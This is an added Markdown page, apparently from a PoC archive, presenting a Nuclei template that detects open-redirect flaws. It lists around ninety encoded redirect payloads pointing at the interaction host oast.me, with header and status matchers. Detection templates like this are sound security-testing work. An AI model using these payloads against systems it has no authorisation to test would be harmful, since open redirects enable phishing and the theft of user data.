@@ -1,0 +1,194 @@
+---
+title: 'open-redirect-generic: Open Redirect - Detection'
+cve: ''
+severity: 中危
+type: ''
+product: open redirect generic
+published: '2025-08-01'
+poc: Public
+language: yaml
+source: https://github.com/projectdiscovery/nuclei-templates/blob/main/http/vulnerabilities/generic/open-redirect-generic.yaml
+biupoc_url: https://poc.biu.life/ti/q0kZnHFz7m-7Guso8JFhnC3xudKMSoRdO60SoldJX7rjHYbntoFe4Zelz41_azUIwD6nDjl9BdGzCvaqjHleuA
+references:
+- https://github.com/projectdiscovery/nuclei-templates/blob/main/http/vulnerabilities/generic/open-redirect-generic.yaml
+- https://owasp.org/www-community/attacks/open_redirect
+- https://learn.snyk.io/lesson/open-redirect/
+- https://cwe.mitre.org/data/definitions/601.html
+- https://portswigger.net/kb/issues/00500100_open-redirection-reflected
+- https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Open%20Redirect/README.md
+- https://www.invicti.com/web-vulnerability-scanner/vulnerabilities/open-redirection
+- https://learn.microsoft.com/en-us/dotnet/fundamentals/code-analysis/quality-rules/ca3007
+- https://medium.com/@varppi/explaining-and-exploiting-open-redirect-vulnerabilities-67dd825e2c49
+- https://projectdiscovery.io/blog/nuclei-templates-november-2025
+---
+
+# open-redirect-generic: Open Redirect - Detection
+
+> 数据来源：[BiuPoC](https://poc.biu.life/ti/q0kZnHFz7m-7Guso8JFhnC3xudKMSoRdO60SoldJX7rjHYbntoFe4Zelz41_azUIwD6nDjl9BdGzCvaqjHleuA) ｜ 归档时间：2026-12-09
+> 仅用于安全研究与授权测试，请勿用于未授权访问。
+
+## 概要
+
+- **危害等级**：中危
+- **影响产品**：open redirect generic
+- **收录日期**：2025-08-01
+- **PoC 状态**：Public
+
+## 描述
+
+An open redirect vulnerability was detected. An attacker can redirect a user to a malicious site and possibly obtain sensitive information, modify data, and/or execute unauthorized operations.
+
+## PoC
+
+```yaml
+id: open-redirect-generic
+
+info:
+  name: Open Redirect - Detection
+  author: afaq,melbadry9,Elmahdi,pxmme1337,Regala_,andirrahmani1,geeknik
+  severity: medium
+  description: An open redirect vulnerability was detected. An attacker can redirect a user to a malicious site and possibly obtain sensitive information, modify data, and/or execute unauthorized operations.
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N
+    cvss-score: 6.1
+    cwe-id: CWE-601
+  metadata:
+    max-request: 93
+  tags: redirect,generic,vuln
+
+http:
+  - method: GET
+    path:
+      - "{{RootURL}}/{{redirect}}"
+
+    payloads:
+      redirect:
+        - '%0a/oast.me/'
+        - '%0d/oast.me/'
+        - '%00/oast.me/'
+        - '%09/oast.me/'
+        - '%5C%5Coast.me/%252e%252e%252f'
+        - '%5Coast.me'
+        - '%5coast.me/%2f%2e%2e'
+        - '%5c{{RootURL}}oast.me/%2f%2e%2e'
+        - '../oast.me'
+        - '.oast.me'
+        - '/%5coast.me'
+        - '////\;@oast.me'
+        - '////oast.me'
+        - '///oast.me'
+        - '///oast.me/%2f%2e%2e'
+        - '///oast.me@//'
+        - '///{{RootURL}}oast.me/%2f%2e%2e'
+        - '//;@oast.me'
+        - '//\/oast.me/'
+        - '//\@oast.me'
+        - '//\oast.me'
+        - '//\toast.me/'
+        - '//oast.me/%2F..'
+        - '//oast.me//'
+        - '//%6f%61%73%74%2e%6d%65'
+        - '//oast.me@//'
+        - '//oast.me\toast.me/'
+        - '//https://oast.me//'
+        - '/<>//oast.me'
+        - '/\/\/oast.me/'
+        - '/\/oast.me'
+        - '/\oast.me'
+        - '/oast.me'
+        - '/oast.me/%2F..'
+        - '/oast.me/'
+        - '/oast.me/..;/css'
+        - '/https:oast.me'
+        - '/{{RootURL}}oast.me/'
+        - '/〱oast.me'
+        - '/〵oast.me'
+        - '/ゝoast.me'
+        - '/ーoast.me'
+        - '/ｰoast.me'
+        - '<>//oast.me'
+        - '@oast.me'
+        - '@https://oast.me'
+        - '\/\/oast.me/'
+        - 'oast%E3%80%82me'
+        - 'oast.me'
+        - 'oast.me/'
+        - 'oast.me//'
+        - 'oast.me;@'
+        - 'https%3a%2f%2foast.me%2f'
+        - 'https:%0a%0doast.me'
+        - 'https://%0a%0doast.me'
+        - 'https://%09/oast.me'
+        - 'https://%2f%2f.oast.me/'
+        - 'https://%3F.oast.me/'
+        - 'https://%5c%5c.oast.me/'
+        - 'https://%5coast.me@'
+        - 'https://%23.oast.me/'
+        - 'https://.oast.me'
+        - 'https://////oast.me'
+        - 'https:///oast.me'
+        - 'https:///oast.me/%2e%2e'
+        - 'https:///oast.me/%2f%2e%2e'
+        - 'https:///oast.me@oast.me/%2e%2e'
+        - 'https:///oast.me@oast.me/%2f%2e%2e'
+        - 'https://:80#@oast.me/'
+        - 'https://:80?@oast.me/'
+        - 'https://:@\@oast.me'
+        - 'https://:@oast.me\@oast.me'
+        - 'https://;@oast.me'
+        - 'https://\toast.me/'
+        - 'https://oast.me/oast.me'
+        - 'https://oast.me/https://oast.me/'
+        - 'https://www.\.oast.me'
+        - 'https:/\/\oast.me'
+        - 'https:/\oast.me'
+        - 'https:/oast.me'
+        - 'https:oast.me'
+        - '{{RootURL}}oast.me'
+        - '〱oast.me'
+        - '〵oast.me'
+        - 'ゝoast.me'
+        - 'ーoast.me'
+        - 'ｰoast.me'
+        - 'redirect/oast.me'
+        - 'cgi-bin/redirect.cgi?oast.me'
+        - 'out?oast.me'
+        - 'login?to=http://oast.me'
+        - '1/_https@oast.me'
+        - 'redirect?targeturl=https://oast.me'
+        - '/?url_redirect=https://oast.me'
+
+    stop-at-first-match: true
+
+    matchers-condition: and
+    matchers:
+      - type: regex
+        part: header
+        regex:
+          - '(?m)^(?:Location\s*?:\s*?)(?:https?:\/\/|\/\/|\/\\\\|\/\\)(?:[a-zA-Z0-9\-_\.@]*)oast\.me\/?(\/|[^.].*)?$' # https://regex101.com/r/ZDYhFh/1
+
+      - type: status
+        status:
+          - 301
+          - 302
+          - 307
+          - 308
+        condition: or
+# digest: 4b0a00483046022100bcd3d81fb53ddc5b41da41324c062c9570124cd0d31f75d94aa3bd1f683e0d45022100e3539360e622abd6808f1fbe5ad6889d6337a9e34e02900d98c219ca7d7efdf3:922c64590222798bb761d5b6d8e72950
+```
+
+独立文件：[`pocs/2025/2025_open-redirect-generic-open-redirect-detection.yaml`](../../pocs/2025/2025_open-redirect-generic-open-redirect-detection.yaml)
+
+
+## 参考链接
+
+- https://github.com/projectdiscovery/nuclei-templates/blob/main/http/vulnerabilities/generic/open-redirect-generic.yaml
+- https://owasp.org/www-community/attacks/open_redirect
+- https://learn.snyk.io/lesson/open-redirect/
+- https://cwe.mitre.org/data/definitions/601.html
+- https://portswigger.net/kb/issues/00500100_open-redirection-reflected
+- https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Open%20Redirect/README.md
+- https://www.invicti.com/web-vulnerability-scanner/vulnerabilities/open-redirection
+- https://learn.microsoft.com/en-us/dotnet/fundamentals/code-analysis/quality-rules/ca3007
+- https://medium.com/@varppi/explaining-and-exploiting-open-redirect-vulnerabilities-67dd825e2c49
+- https://projectdiscovery.io/blog/nuclei-templates-november-2025
